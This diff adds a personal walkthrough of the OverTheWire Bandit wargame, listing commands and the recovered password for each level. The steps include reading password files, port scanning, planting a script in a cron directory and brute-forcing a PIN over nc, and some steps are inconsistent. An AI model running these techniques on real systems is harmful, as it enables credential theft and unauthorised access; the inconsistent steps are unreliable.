@@ -1,0 +1,284 @@
+ssh bandit0@bandit.labs.overthewire.org -p 2220
+entered password: bandit0
+
+ls -alps
+cat readme
+we get put the password:ZjLjTmM6FvvyRnrb2rfNWOZOTa6ip5If
+exit
+change level: ssh bandit1@bandit.labs.overthewire.org -p 2220
+
+-Established a secure remote connection to the server, listed all files in the current directory, displayed the text content of the "readme" file, exit the current session, authenticated as the next user 
+
+ls -alps
+cat ./-
+obtain password: 263JGJPfgU6LtdEvgfWU1XP5yac29mFx
+exit
+change level: ssh bandit2@bandit.labs.overthewire.org -p 2220
+
+-Listed all files in the current directory, read the file named -, obtain password, exit the current session, Authenticated as the next user
+
+ls -alps
+cat spaces\ in\ this\ filename
+obtain password:MNk8KNH3Usiio41PRUEoDFPqfxLPlSmx
+exit
+change level: ssh bandit3@bandit.labs.overthewire.org -p 2220
+
+-Listed the files in the current directory, treat the entire string as one filename instead of multiple arguments and open it, extracted the cleartext password, exit the current session, Authenticated as the next user
+
+ls -alps
+cd inhere/
+ls -al
+cat .hidden
+obtain password:2WmrDFRmJIq3IPxneAaMGhap0pFhF3NJ
+exit
+change level: ssh bandit4@bandit.labs.overthewire.org -p 2220
+put password
+
+-Listed the files in the current directory, changed the current working directory to enter the inhere folder, list all files, read the contents of the hidden file, captured the revealed string, exit the current session, authenticated as the next user
+
+ls -alps
+cd inhere/
+ls
+find . -type f | xargs file
+cat ./-file07
+obtain password:4oQYVPkxZOOEOO5pTW81FB8j8lxXGUQw
+exit
+change level: ssh bandit5@bandit.labs.overthewire.org -p 2220
+put password
+
+-Listed the files in the current directory, changed the working directory to enter the inhere, listed the contents of the folder, find all files and identifies the data type, read the contents of the only file identified as ASCII text, obtain password from file, exit the current session, authenticated as the next user
+
+
+ls
+cd inhere/
+find . -type f -size 1033c !-executable
+cat ./maybehere07/.file2
+obtain password:HWasnPhtq9AVKe0dmk45nxy20cvUa6EG
+exit
+change level: ssh bandit6@bandit.labs.overthewire.org -p 2220
+put password
+
+-Listed the files in the current directory, changed the working directory, filter for a regular file that is exactly 1033 bytes and not executable, read the contents, get password, exit the current session, authenticated as the next user
+
+find / -type f -user bandit7 -group bandit6 -size 33c
+you get the password file
+cat <password file>
+obtain password: morbNTDkSW6jIlUc0ymOdMaLnOlFVAaj
+exit
+change level: ssh bandit7@bandit.labs.overthewire.org -p 2220
+put password
+
+-search for a regular file owned by user bandit7, belonging to group bandit6 and 33 bytes in size, display the contents of the identified password file, obtain password, exit the current session, authenticated as the next user
+
+ls -alps
+strings data.txt | grep "millionth"
+obtain password:dfwvzFQi4mU0wfNbFOe9RoWskMLg7eEc
+exit
+change level: ssh bandit8@bandit.labs.overthewire.org -p 2220
+put password
+
+-Listed the files in the current directory, we use strings to extract readable text from the file and piped the output into grep to isolate the line containing the specific keyword millionth, obtain password, exit the current session, authenticated as the next user
+
+cat data.txt
+sort data.txt
+sort data.txt | uniq -c
+copy the 1 password:4CKMh1JI91bUIZZPXDqGanal4xvAg0JM
+exit
+change level: ssh bandit9@bandit.labs.overthewire.org -p 2220
+put password
+
+-view the file, piped the sorted data into uniq with the -c flag to see how many times each line appeared, copied the single line that had a count of "1", obtain password, exit the current session, authenticated as the next user
+
+
+strings data.txt | grep "="
+obtain password:FGUW5ilLVJrxX9kMYMmlN4MgbpfMiqey
+exit
+change level: ssh bandit10@bandit.labs.overthewire.org -p 2220
+put password
+
+-scanned the binary file to display only the sequences of printable characters, filtered the extracted strings to locate the line containing multiple equal to signs, obtain password, exit the current session, authenticated as the next user
+
+
+cat data.txt
+base64 -d data.txt
+obtain password: dtR173fZKb0RRsDFSGsg2RWnpNVj3qRr
+exit
+change level: ssh bandit11@bandit.labs.overthewire.org -p 2220
+put password
+
+-displayed the file contents, applied the decode flag to convert the encoded block back into a readable password, obtain password, exit the current session, authenticated as the next user
+
+cat data.txt
+7x16WNeHIi5YkIhWsfFIqoognUTyj9Q4
+exit
+change level: ssh bandit12@bandit.labs.overthewire.org -p 2220
+put password
+
+-displayed the contents of the file, used the translate command to shift every character, obtain password, exit the current session, authenticated as the next user
+
+mkdir /tmp/datalevel12
+cp data.txt /tmp/datalevel12
+cd /tmp/datalevel12
+xxd -r data.txt > data.bin
+file data.bin
+mv data.bin data.gz
+gunzip data.gz
+file data
+mv data data.bz2
+bzip2 -d data.bz2
+file data
+mv data data.gz
+gunzip data.gz
+file data
+tar -xf data
+file data5.bin
+tar -xf data5.bin
+file data6.bin
+mv data6.bin data6.bz2
+bzip2 -d data6.bz2
+file data6
+tar -xf data6
+file data8.bin
+mv data8.bin data8.gz
+gunzip data8.gz
+file data8
+cat data8
+obtain password:FO5dwFsc0cbaIiH0h8J2eUks2vdTDwAn
+exit
+change level: ssh bandit13@bandit.labs.overthewire.org -p 2220
+put password
+
+-created a writable workspace in the tmp directory and copied the file, used the xxd command with the reverse flag to convert the hexadecimal text  back into a raw binary file, used the file command to identify the compression format required for the next step, renamed files to include correct extensions, displayed the final uncompressed file, obtain password, exit the current session, authenticated as the next user
+
+ls
+cat sshkey.private
+exit bandit
+nano key.txt
+chmod 600 key.txt
+ssh -i key.txt bandit14@bandit.labs.overthewire.org -p 2220
+cat /etc/bandit_pass/bandit14
+get password:MU4VWeTyJk8ROof1qqmcBPaLh7lDCPvS
+exit
+
+-displayed the contents of the file, displayed the contents of the RSA private key, create a new file and paste the private key data, restricted the file permissions so only the owner can read it, used the identity flag to authenticate the SSH session using the private key, accessed the password file, obtain password, exit the current session, authenticated as the next user
+
+change level: ssh bandit14@bandit.labs.overthewire.org -p 2220
+nc localhost 30000 and prev password
+8xCjnmgoKbGLhHFAZlGE5Tmu4M2tKJQo
+put password
+
+-logged into the server, used nc, to open a raw TCP connection to port 30000, typed the password for bandit14,  obtain password, exit the current session, authenticated as the next user
+
+ssh bandit15@bandit.labs.overthewire.org -p 2220
+openssl s_client -connect localhost:30001
+after connection scroll down and paste old password
+obtain password:kSkvUpMQ7lBYyCM4GBPvCvT1BfWRy0Dx
+exit
+change level: ssh bandit16@bandit.labs.overthewire.org -p 2220
+put password
+
+-initiated a secure SSL connection to the local service, submitted the current level's password into the encrypted stream, obtain password, exit the current session, authenticated as the next user
+
+ssh bandit16@bandit.labs.overthewire.org -p 2220
+nmap -p 31000-32000 localhost
+ncat --ssl localhost 31790
+copy paste key
+exit
+nano key17.txt
+chmod 600 key17.txt
+ssh -i key17.txt bandit17@bandit.labs.overthewire.org -p 2220
+cat /etc/bandit_pass/bandit17
+password:EReVavePLFHtFlFsjn3hyzMlvSuSAcRD
+
+-used the nmap to scan a range of 1,000 ports on the local to find which services were active, connected to the active port using an SSL tunnel to submit the current password, created a new local file to store the RSA private key, applied strict permissions to the key file, used the identity file and log in as bandit17,obtain password, exit the current session, authenticated as the next user
+
+ssh bandit17@bandit.labs.overthewire.org -p 2220
+ls
+diff passwords.old passwords.new
+password:x2gLTTjFwMOhQ8oWNbMN362QKxfRqGlO
+
+-displayed the contents of the file,executed the diff command, extracted the unique string found in passwords.new that did not exist in the older version, exit the current session, authenticated as the next user
+
+ssh bandit18@bandit.labs.overthewire.org -p 2220
+ssh bandit18@bandit.labs.overthewire.org -p 2220 cat readme
+password:cGWpMaKXVwDUNgPAVJbWYuGHVn9zl3j8
+
+-initial attempt to log in normally, appended the cat readme command to the end of the SSH connection string, read the readme file and capture the password for the next level, exit the current session, authenticated as the next user
+
+ssh bandit19@bandit.labs.overthewire.org -p 2220
+ls
+./bandit20-do cat /etc/bandit_pass/bandit20
+password:0qXahG8ZjOVMN9Ghs7iOWsCfZyXOUbYO
+
+-displayed the contents of the file, run the cat command, bandit19 cannot read the bandit20 password file, but because the wrapper elevated your permissions to bandit20 for that moment, the file was accessible,obtain password, exit the current session, authenticated as the next user
+
+starting terminal 2 first
+ssh bandit20@bandit.labs.overthewire.org -p 2220
+nc -l -p 12345
+start terminal second
+ssh bandit20@bandit.labs.overthewire.org -p 2220
+./suconnect 12345
+back to terminal 2 and paste your previous password
+password:EeoULMCra2q0dSkYj561DX7s1CpBuOBt
+
+-used ncat to set up a local server listening on port 12345, ran the binary file, read a string, and compare it to the bandit20 password, sending the current level's password through the open ncat listener, suconnect program responded by printing the password for bandit21, exit the current session, authenticated as the next user
+
+ssh bandit21@bandit.labs.overthewire.org -p 2220
+ls /etc/cron.d
+cat /etc/cron.d/cronjob_bandit22
+cat /usr/bin/cronjob_bandit22.sh
+cat /etc/bandit_pass/bandit22 > /tmp/file name
+cat /tmp/file name
+password:tRae0UfB9v0UzbCdn9cY0gQnds9GF58Q
+
+-checked the system's cron directory to find any scheduled task, read the cron configuration file, inspected the shell script's source code, accessed the temporary file where the script gave the password, obtain password, exit the current session, authenticated as the next user
+
+ssh bandit22@bandit.labs.overthewire.org -p 2220
+cat /usr/bin/cronjob_bandit23.sh
+echo I am user bandit23 | md5sum
+copy the hash part before the hyphen
+cat /tmp/<hash_value>
+password:0Zf11ioIjMVN551jX3CmStKLYqjk54Ga
+
+-inspected the shell script to understand how it determines where to store the password, manually replicated the script's logic, used the resulting hash value to locate the temporary file where the bandit23 password had been hidden, obtain password, exit the current session, authenticated as the next user
+
+ls /etc/cron.d/
+cat /etc/cron.d/cronjob_bandit24
+cat /usr/bin/cronjob_bandit24.sh
+mkdir -p /tmp/myfile
+cd /tmp/myfile
+cat /etc/bandit_pass/bandit24
+nano brute.sh
+#!/bin/bash
+pass="passcode"
+
+for i in {0000..9999}; do
+    echo "$pass $i"
+done
+
+chmod +x brute.sh
+./brute.sh | nc localhost 30002 > result.txt
+grep -v "Wrong" result.txt
+password:iCi86ttT4KSNe1armKiwbQNmB3YJP3q4
+
+- created a bash script with a for loop to generate every possible 4-digit combination, prepended by the bandit24 password, changed the file permissions, piped the output of your script directly into ncat, saving the responses to a file, used the invert-match flag with grep to filter out all the wrong responses, leaving only the successful attempt and the new password, obtain password, exit the current session, authenticated as the next user
+
+ssh bandit23@bandit.labs.overthewire.org -p 2220
+mkdir /tmp/myfile23
+cd /tmp/myfile23
+nano steal.sh
+cat /etc/bandit_pass/bandit24 > /tmp/myfile23/pass
+chmod +x script.sh
+cp script.sh /var/spool/bandit24/
+sleep 60
+cat /tmp/myfile23/pass
+
+-created a workspace where you have write permissions,wrote a script  using the permissions of the cron job runner, cron jobs typically run on a 1minute cycle, wait for the clock to hit the next minute, once the cron job executed your script, it created this file with the password inside
+
+ssh bandit24@bandit.labs.overthewire.org -p 2220
+for i in {0000..9999}
+do
+  echo "prev password $i"
+done | nc localhost 30002
+
+-bash feature that automatically generates a sequence,by using four zeros, bash ensures the output is padded ,piped the entire list of 10,000 guesses into a single TCP connection, instead of opening and closing the connection for every guess, you sent them in one continuous stream, which is significantly faster.
